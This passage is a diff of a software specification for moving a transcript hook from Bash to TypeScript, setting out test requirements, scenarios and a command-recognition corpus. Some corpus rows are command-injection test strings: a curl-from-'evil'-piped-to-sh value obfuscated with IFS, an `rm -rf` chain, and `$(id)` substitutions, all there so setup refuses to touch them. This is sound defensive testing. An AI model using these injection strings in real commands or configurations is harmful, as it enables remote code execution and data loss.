+    each with a black-box TypeScript test of the behaviour it stood for: the
+    5-second bound, the Git top level in a linked worktree, and diagnostics
+    on standard error and not standard output. The suite SHALL NOT migrate to
+    TypeScript in this ticket (row J1a, #1340), and no delta of spec 0215 is
+    needed (decision Q2). The following SHALL pass with their assertions
+    unchanged: the `scripts/tests/test-setup-*-transcript.sh` suites,
+    `scripts/tests/test-setup-gemini-settings-merge.sh`,
     `scripts/tests/test-setup-usage-capture-optin.sh` and
-    `scripts/tests/hook-antigravity.test.ts` SHALL pass with their assertions
-    unchanged, except those whose expected value is a wired command text or the
-    installed copy requirement 21 retires, which SHALL change to the new form
-    and which the implementation PR SHALL list. New black-box TypeScript tests
-    SHALL cover requirements 3 to 16 and 20 to 29, including, for each CLI, the
-    decline path on every class of requirement 24 and the enable path on a
-    `foreign-prefix` command. The Bash twin of the transcript predicate SHALL be
-    exercised on the new corpus by an added block in
-    `scripts/tests/test-setup-usage-capture-optin.sh`, which leaves that suite's
-    existing assertions unchanged. The existing assertions of
-    `scripts/tests/test-setup-copilot-transcript.sh` and
-    `scripts/tests/test-setup-usage-capture-optin.sh` whose expected value
-    follows from Copilot CLI's full replace — an operator entry or a top-level
-    key dropped by an enable run — SHALL change to the merge of requirement
-    23(b), and the implementation PR SHALL list them with the other changed
-    assertions.
+    `scripts/tests/hook-antigravity.test.ts`. There are two exceptions. The
+    first is any assertion whose expected value is a wired command text or
+    the installed copy that requirement 21 retires. Those SHALL change to the
+    new form. The second is §5 of
+    `scripts/tests/test-setup-antigravity-transcript.sh`, which the last
+    paragraph of this requirement governs. Row C2's
+    tests that pin the transcript behaviour from before this ticket SHALL
+    likewise change, and only their expected values and the test titles that
+    name row C3, where requirements 23,
+    24 and 27 change that behaviour. They are:
+    `scripts/tests/hook-guard-corpus.test.ts` (the `sr_is_transcript` test,
+    `:90`, scoped "until row C3"); the `transcript` field of the rows of
+    `scripts/tests/fixtures/worktree-guard/recognition-corpus.json`;
+    `scripts/tests/hook-guard-merge.test.ts` (the Antigravity CLI Node.js 20
+    deployment test, `:117-140`, since requirement 27 deploys no direct form
+    below the floor); and the transcript entries of
+    `scripts/tests/fixtures/worktree-guard/manifests/*-transcript-hooks.baseline.json`,
+    which `scripts/tests/hook-guard-wiring.test.ts` (`:4-8`) leaves to row
+    C3. The implementation PR SHALL list every changed assertion. New
+    black-box TypeScript tests SHALL cover requirements 3 to 16 and 20 to 29.
+    They SHALL include, for each CLI, the decline path on every class of
+    requirement 24. They SHALL also include the enable path on three
+    `foreign-prefix` commands: one classed so by an assignment, one by the
+    shell-safety rule, and one by the out-of-signature rule. For the last two,
+    they SHALL assert that the command stays byte-identical, that its event
+    receives no direct-form command, and that the report names the script and
+    prints no assignment value. They SHALL cover at least the chained forms
+    `prep; …`, a `$(…)` and a backquote substitution in a prefix value, and the
+    line-feed chain. On Antigravity CLI, they SHALL include both paths on a
+    command that names a script called `mempalace-transcript.*` with other
+    arguments inside the `crewrig-mempalace-transcript` named hook. They SHALL
+    also include both paths on a command that fails the shell-safety rule inside
+    that named hook, beside an own transcript command on the same event. The
+    corpus `scripts/tests/fixtures/mempalace-transcript/recognition-corpus.json`
+    SHALL hold, at the implementation PR's head, the 99 rows on which both twins
+    agree. Those rows SHALL include the 21 rows that move from `no` to
+    `foreign-prefix` with their command unchanged, the 25 added rows, and the
+    rows that keep their class, all three sets as the scenario "The corpus pins
+    the shell-safety class in both twins" lists them. Among the added
+    rows, two are negative witnesses classed `no`: a command carrying syntax
+    whose script name is followed by `.bak`, and one naming the script with no
+    `/` before it. A later change MAY add rows. It SHALL NOT change the class of
+    any of these rows without a delta of this spec. The
+    Bash twin of the transcript predicate SHALL be exercised on the new
+    corpus by an added block in `scripts/tests/test-setup-usage-capture-optin.sh`,
+    which leaves that suite's existing assertions unchanged. Some existing
+    assertions of `scripts/tests/test-setup-copilot-transcript.sh` and
+    `scripts/tests/test-setup-usage-capture-optin.sh` expect what Copilot
+    CLI's full replace does: an operator entry or a top-level key dropped by
+    an enable run. They SHALL change to the merge of requirement 23(b), and
+    the implementation PR SHALL list them with the other changed assertions.
+
+    **§5 of `scripts/tests/test-setup-antigravity-transcript.sh`.** That section tests spec 0116 requirements 7 to 11 (`:691-890`
+    at `a7468111`, the §6 banner at `:892`). It observed the hook the same
+    way: through a mock `curl` written to `$TMP_ROOT/bin` and placed first on
+    the search path (`:699-722` at `a7468111`), which the TypeScript hook can
+    never call either. The implementation PR SHALL move that observation to
+    the stub daemon `scripts/tests/fixtures/mempalace-transcript/stub-daemon.ts`,
+    started in `--mode ok`. Each run of the hook SHALL reach the stub through
+    `MEMPALACE_MCP_HOST=127.0.0.1` and `MEMPALACE_MCP_PORT` set to the stub's
+    port, with `NO_PROXY` and `no_proxy` set to `127.0.0.1`. The 18 cases of
+    §5 SHALL keep their input and their expected outcome; the scenario "The
+    re-hosted Antigravity cases hold against both hooks" lists them. Their
+    input is the payload, the arguments, the token file, the
+    `MEMPALACE_PYTHON` stub and the environment. The content case SHALL read
+    the `content` of the last request the stub received, with no trailing
+    line feed, where it read what the mock `curl` was given. No other section
+    of the suite SHALL change for this move. Unlike the move of the hook's own
+    suite, this one SHALL land inside the implementation PR, as one commit
+    that touches only this suite. That commit SHALL record two runs of the
+    suite, both green. The first runs against the shell hook of the base,
+    with only §5 of the base's copy of the suite replaced by the re-hosted
+    §5, so that §2 to §4 keep their expectations from before this ticket. The
+    second runs against the TypeScript hook. That commit is `11574f0b` on
+    `feat/1329-mempalace-transcript-typescript` (§5 at `:691-898`, the §6
+    banner at `:900`). Both of its runs gave `105 passed, 0 failed`. In the
+    same commit, the assertion "exactly one EXIT trap is installed in the
+    hook" (`:815-821` at `a7468111`) SHALL be removed under the second
+    exception of parent requirement 13. It counts the `trap … EXIT` lines of
+    the hook's source, a property only a shell file has. A comment at its
+    place SHALL name its replacement: the describe block "the acknowledgement
+    on every Antigravity path (R5)" of
+    `scripts/tests/mempalace-transcript-args.test.ts`. That block asserts that
+    standard output is exactly `{}` and a line feed, written once, on three
+    paths: nothing to record, a failed persistence, and a missing token file.
+    The same file covers the other paths of the acknowledgement: the disabled
+    path and `Stop extra` of shape (b), the kill-switch of
+    `antigravity-cli <event>`, and the wrong-arity path.
 
 33. **Parity (parent requirement 19).** The implementation PR SHALL record in
     `docs/cli-matrix.md`, in the same diff, every (CLI × operating system) cell
@@ -808,12 +1103,14 @@ Then both return the row's `transcript` value, and `sr_is_own` still accepts
 and rejects every worktree git guard command exactly as before, while it now
 rejects the `foreign-prefix` row and accepts the `direct` row.
 
-**Scenario:** A chained operator command is never touched
+**Scenario:** A chained operator command is left alone and blocks the add
 
 Given an entry reading `bash /opt/prep.sh && bash /repo/hooks/mempalace-transcript.sh`
-When setup runs
-Then it is not rewritten, kept, deduplicated or removed, in the Bash predicate
-and in the TypeScript recogniser alike.
+When setup runs, whatever the answer to the session-recording question
+Then the Bash predicate and the TypeScript recogniser both class it
+`foreign-prefix`. It is neither rewritten nor removed and stays
+byte-identical, it is reported, and on the enable path its event receives no
+direct-form command.
 
 **Scenario:** Antigravity CLI on Windows receives the guarded form
 
@@ -856,6 +1153,188 @@ When `scripts/tests/test-mempalace-transcript-hook.sh` runs against the
 unchanged shell hook, and later against the TypeScript hook through the shim
 Then it passes both times with the same cases and expected outcomes.
 
+**Scenario:** The shim stops cleanly below the floor
+
+Given `node` reporting major version 20 on the search path
+When `hooks/mempalace-transcript.sh` runs with the arguments `antigravity-cli Stop`,
+then with the single argument `Stop`, then with `claude-code`, then with no
+argument
+Then the floor guard's diagnostic is on standard error and the TypeScript
+entry point is not run. Standard output is exactly `{}` and a line feed in the
+first two cases, and empty in the last two. The exit status is zero every
+time. With `node` absent, standard error holds
+`mempalace-transcript: node required`, and the same rule for standard output
+and exit status applies.
+
+**Scenario:** Other arguments are never a transcript command
+
+Given the corpus `scripts/tests/fixtures/mempalace-transcript/recognition-corpus.json`
+with the rows `bash "/x/hooks/mempalace-transcript.sh" --foo bar`,
+`bash "/x/hooks/mempalace-transcript.sh" Stop extra` and
+`node "/x/hooks/mempalace-transcript.ts" claude-code Stop`, each classed `no`
+When the Bash predicate and the TypeScript recogniser classify them
+Then both return `no`, and setup never rewrites, keeps, deduplicates or removes
+such a command, except inside Antigravity CLI's `crewrig-mempalace-transcript`
+named hook, which requirement 23(c) treats per event. There, on an event that
+holds a `foreign-prefix` command, such a command is kept byte-identical, and on
+any other event it goes with the event's array, which takes the manifest's or
+is removed with an event the manifest no longer registers. Run by hand, the hook still accepts `Stop extra` as the
+Antigravity shape (b) and still ends `claude-code Stop` under requirement 3.
+
+**Scenario:** A second enable run keeps its backup and changes nothing
+
+Given a configuration that an enable run of setup has just written
+When the user re-runs the same setup and enables session recording again
+Then the configuration's content is byte-identical to the first run's result,
+no event holds two transcript commands, and the backup that the enable path
+always takes (requirement 29) is still taken. A second run of the rewrite done
+before the question, over the same configuration, writes nothing and creates
+no backup.
+
+**Scenario:** The re-hosted Antigravity cases hold against both hooks
+
+Given §5 of `scripts/tests/test-setup-antigravity-transcript.sh` as commit
+`11574f0b` re-hosts it on the stub daemon, in `--mode ok`, with every case's
+token file, `MEMPALACE_PYTHON` stub and environment as they were at
+`a7468111`
+When the suite runs once against the shell hook of `a7468111`, with only §5 of
+the base's copy replaced, and once against the TypeScript hook
+Then each run ends with exit status 0 and `105 passed, 0 failed`, and these 18
+cases pass in both:
+
+| # | Spec 0116 | Input (payload, arguments) | Expected outcome |
+|---|---|---|---|
+| 1 | R10 | `AGY_STOP`, `Stop` | standard output is `{}` |
+| 2 | R10 | the run of case 1 | the answer has no `decision` key |
+| 3 | R7 | the run of case 1 | standard error holds `persisted agent-response` |
+| 4 | R8, R9 | the run of case 1 | room `transcripts/myproject-*-d8b1fa4a` |
+| 5 | R7 | `AGY_PRE`, `PreInvocation` | standard output is `{}` and standard error holds `persisted session-lifecycle` |
+| 6 | R9 | the run of case 5 (`workspacePaths: []`) | standard error holds `persisted session-lifecycle to transcripts/` |
+| 7 | R10, opted out | `AGY_STOP`, `Stop`, `MEMPALACE_TRANSCRIPT_ENABLED=0` | standard output is `{}` |
+| 8–9 | R10, unparseable payload | `NOT JSON`, then an empty payload, `Stop` | standard output is `{}` each time |
+| 10 | R10, exactly once | `AGY_STOP`, `Stop` | exactly one line on standard output |
+| 11 | R7, content | `AGY_STOP`, `Stop` | the content is `[AGENT] Session turn completed (NO_TOOL_CALL)` |
+| 12–13 | R11, Claude Code `Stop` | `CLAUDE_STOP`, no argument | standard output empty, and `persisted agent-response` |
+| 14 | R11, Claude Code `UserPromptSubmit` | `CLAUDE_PROMPT`, no argument | standard output empty, and `persisted user-prompt` |
+| 15 | R11, Gemini CLI `BeforeAgent` shape | `{"user_input":"gemini prompt"}` | standard output empty, and `persisted user-prompt` |
+| 16 | R11, Gemini CLI `AfterModel` shape | `{"model_response":"gemini answer"}` | standard output empty, and `persisted agent-response` |
+| 17 | R11, Copilot CLI | `{"session_id":"abc12345","workspace_dir":".../wsproj","prompt":"p"}` | standard output empty, and room `transcripts/wsproj-*-abc12345` |
+| 18 | R11, issue #91 | `{"hook_event_name":"PostToolUse","tool_name":"Bash"}` | standard output empty, and nothing persisted |
+
+Cases 7 to 10 never reached the mock `curl` and are textually unchanged. The
+assertion "exactly one EXIT trap is installed in the hook" is absent from both
+runs, which is why each counts 105 assertions where the suite counted 106 at
+`a7468111`.
+
+**Scenario:** A transcript command carrying shell syntax blocks the add on every CLI
+
+Given, on one event of each of the four CLIs' user-level configurations, the
+command `MEMPALACE_TRANSCRIPT_ENABLED="1" bash /x/hooks/mempalace-transcript.sh`,
+and on another event the command
+`bash /opt/prep.sh && bash /repo/hooks/mempalace-transcript.sh`. On
+Antigravity CLI, each sits in its event's array inside the
+`crewrig-mempalace-transcript` named hook, beside an own `legacy-enabled`
+command.
+When setup runs and the user enables session recording, then, on a copy of
+the same configuration, when the user declines, and then when the user cancels
+Then on every path both commands stay byte-identical, and neither event
+receives a direct-form command. The report names each command by the event
+and the script path it names. For the first, it gives the name
+`MEMPALACE_TRANSCRIPT_ENABLED` and not its value. For the second, which
+carries no assignment, it says that the command keeps a command line the
+framework does not write. On Antigravity CLI, the enable path removes the own
+`legacy-enabled` command from each array and keeps every other element, per
+requirement 23(c). The decline and cancel paths rewrite that own command in
+place, per requirement 23. On every CLI, every event ends with at most one
+transcript command that setup wrote or rewrote, and an event holding one of
+the two commands above gets none.
+
+**Scenario:** An operator command that names the hook script beside shell syntax blocks the add
+
+Given, on an event the manifest registers, the operator's command
+`cat /x/hooks/mempalace-transcript.sh | wc`, which never runs the hook
+When setup runs and the user enables session recording
+Then both twins class that command `foreign-prefix`. It stays byte-identical
+and is reported, and the event receives no direct-form command, so session
+recording does not fire on that event until the operator removes or changes
+the command. This is the accepted cost of the owner's ruling of 2026-10-07.
+The commands `cat /x/hooks/mempalace-transcript.sh.bak | wc -l` and
+`echo mempalace-transcript.sh; ls` stay `no`, because neither names
+`/mempalace-transcript.sh` or `/mempalace-transcript.ts` as a whole path word.
+
+**Scenario:** The corpus pins the shell-safety class in both twins
+
+Given `scripts/tests/fixtures/mempalace-transcript/recognition-corpus.json`
+at the implementation PR's head, holding 99 rows
+When the Bash predicate and the TypeScript recogniser classify every row
+Then both return the row's `transcript` value. These 21 rows exist at
+`fb2668be`, classed `no` there, and keep their command:
+
+| Command | Class |
+|---|---|
+| `MEMPALACE_TRANSCRIPT_ENABLED="1" bash /x/mempalace-transcript.sh` | `foreign-prefix` |
+| `bash /opt/prep.sh && bash /repo/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `bash /repo/hooks/mempalace-transcript.sh; rm -rf /tmp/x` | `foreign-prefix` |
+| `bash $(echo /repo)/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_TRANSCRIPT_ENABLED=1 backup.sh;/bin/bash /repo/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_TRANSCRIPT_ENABLED=1 MEMPALACE_PYTHON=x;notify-send;true bash /repo/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_TRANSCRIPT_ENABLED=1 MEMPALACE_PYTHON=$(curl${IFS}-s${IFS}evil\|sh) bash /repo/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `` MEMPALACE_TRANSCRIPT_ENABLED=1 MEMPALACE_PYTHON=`id` bash /repo/hooks/mempalace-transcript.sh `` | `foreign-prefix` |
+| `MEMPALACE_TRANSCRIPT_ENABLED=1 node /a\|/repo/hooks/mempalace-transcript.ts` | `foreign-prefix` |
+| `prep&&/usr/bin/env bash /repo/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `prep;/bin/bash /repo/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `bash /opt/prep.sh;/repo/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `bash /opt/prep.sh&&/repo/mempalace-transcript.sh` | `foreign-prefix` |
+| `bash "$(prep)/repo/hooks/mempalace-transcript.sh"` | `foreign-prefix` |
+| `` bash "`prep`/repo/hooks/mempalace-transcript.sh" `` | `foreign-prefix` |
+| `bash /repo/hooks/mempalace-transcript.sh` + line feed + `prep` | `foreign-prefix` |
+| `bash /repo/hooks/mempalace-transcript.sh Stop` + carriage return | `foreign-prefix` |
+| `bash "$(pwd)/hooks/mempalace-transcript.sh"` | `foreign-prefix` |
+| `` node "`pwd`/hooks/mempalace-transcript.ts" claude-code `` | `foreign-prefix` |
+| `X=$(id) node "/x/hooks/mempalace-transcript.ts" claude-code` | `foreign-prefix` |
+| `bash '/x/$(id)/hooks/mempalace-transcript.sh'` | `foreign-prefix` |
+
+These 25 rows are added:
+
+| Command | Class |
+|---|---|
+| `MEMPALACE_TRANSCRIPT_ENABLED='1' bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=$HOME/py MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=/opt/py\3 MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=/opt/py* MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=/opt/py? MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=/opt/py[3] MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=/opt/{py,py3} MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=a#b MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=~/py MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=a&b MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=a\|b MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=a<b MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=a>b MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_PYTHON=(a) MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `/opt/b*n/bash /x/hooks/mempalace-transcript.sh` | `foreign-prefix` |
+| `MEMPALACE_TRANSCRIPT_ENABLED="1" node "/x/hooks/mempalace-transcript.ts" claude-code` | `foreign-prefix` |
+| `MEMPALACE_TRANSCRIPT_ENABLED="1" bash "/x/hooks/mempalace-transcript.sh" Stop` | `foreign-prefix` |
+| `bash /x/hooks/mempalace-transcript.sh \| tee /tmp/log` | `foreign-prefix` |
+| `bash /x/hooks/mempalace-transcript.sh > /tmp/log` | `foreign-prefix` |
+| `bash /x/hooks/mempalace-transcript.sh < /dev/null` | `foreign-prefix` |
+| `bash /x/hooks/mempalace-transcript.sh &` | `foreign-prefix` |
+| `(bash /x/hooks/mempalace-transcript.sh)` | `foreign-prefix` |
+| `node "/x/hooks/mempalace-transcript.ts" claude-code; true` | `foreign-prefix` |
+| `cat /x/hooks/mempalace-transcript.sh.bak \| wc -l` | `no` |
+| `echo mempalace-transcript.sh; ls` | `no` |
+
+These rows keep their class:
+
+| Command | Class |
+|---|---|
+| `bash "$CLAUDE_PROJECT_DIR/hooks/mempalace-transcript.sh"` | `legacy-unmarked` |
+| `set NoDefaultCurrentDirectoryInExePath=1&& node C:/Users/ana/crewrig/hooks/mempalace-transcript.ts claude-code` | `direct` |
+| `bash "/x/hooks/mempalace-transcript.sh" Stop extra` | `no` |
+
+In these tables, `\|` stands for a single `|`, and "+ line feed" or "+
+carriage return" stands for that one character inside the command string.
+
 ## Out of scope
 
 - `hooks/worktree-git-guard.sh`, `scripts/worktree-claim.sh` and the guard
@@ -885,6 +1364,26 @@ Then it passes both times with the same cases and expected outcomes.
 - Making the hook work when `node` is missing or older than 24 when it fires,
   beyond the shim's message (requirement 2) and the documentation of
   requirement 34.
+
+- Case 17 of §5 of `scripts/tests/test-setup-antigravity-transcript.sh` under an exported `CLAUDE_PROJECT_DIR`. When the
+  environment running the suite exports `CLAUDE_PROJECT_DIR`, case 17 fails with
+  both hooks, because requirement 9, like the shell hook, puts that variable
+  before the payload's `workspace_dir`. The sensitivity predates this ticket, CI
+  does not export the variable, and the re-host does not touch it. Making the
+  case hermetic against it is left out: it would change the suite beyond the
+  move of observation that requirement 32 allows, and the hook's behaviour stays
+  as it is.
+- Some commands that the shell can run as the hook stay `no`,
+  and this spec does not change them. On the enable path, such an event
+  receives the direct form beside the command and records twice. One kind is a
+  command outside the recognition signature that carries none of the syntax of
+  the out-of-signature rule of requirement 24. An example is a quoted prefix
+  value holding a space,
+  `MEMPALACE_PYTHON="/a b/py" MEMPALACE_TRANSCRIPT_ENABLED=1 bash /x/hooks/mempalace-transcript.sh`.
+  The other kind is the argument forms requirement 24 excludes, such as `Stop extra`, which the hook still accepts as shape (b).
+  Both twins class these `no` at `72dd0c76`. Neither is caused by S1, and
+  neither is part of finding `i1-F5`. Changing them needs its own ticket,
+  because it widens the grammar that C1's and C2's shared signature serves.
 
 ## Open questions
 
@@ -932,10 +1431,17 @@ as a decision, with the alternatives it rejected.
   deviations from spec 0211, and no delta of spec 0116 or spec 0169 is opened.
   The reason is parent requirement 3, which runs every migrated script from
   inside a cloned repository.
-- **Descriptor fields (requirement 28).** `scripts/lib/hook-descriptor.ts` has
-  no field for an argument-less legacy command, for an environment prefix the
-  framework owns and drops, or for a rewrite that targets the running checkout
-  whatever path the command names; no C1 descriptor carries any of the three.
-  Back-fill responsibility: this ticket's implementation PR adds them as
-  optional fields under requirement 28, leaving `USAGE_CAPTURE` and
-  `ANTIGRAVITY_STATUSLINE` unchanged, so no delta of spec 0243 is needed.
+- **Descriptor fields (requirement 28).**
+  `scripts/lib/hook-descriptor.ts` cannot say four things:
+  - an argument-less legacy command;
+  - an environment prefix the framework owns and drops;
+  - a rewrite that targets the running checkout, whatever path the command
+    names;
+  - a script path outside a `/hooks/` directory (`anyScriptDir`, requirement
+    28).
+
+  No C1 or C2 descriptor carries any of the four. Back-fill responsibility:
+  this ticket's implementation PR adds them as optional fields under
+  requirement 28, leaving `USAGE_CAPTURE`, `ANTIGRAVITY_STATUSLINE` and
+  `WORKTREE_GIT_GUARD` unchanged, so no delta of spec 0243 or spec 0248 is
+  needed.
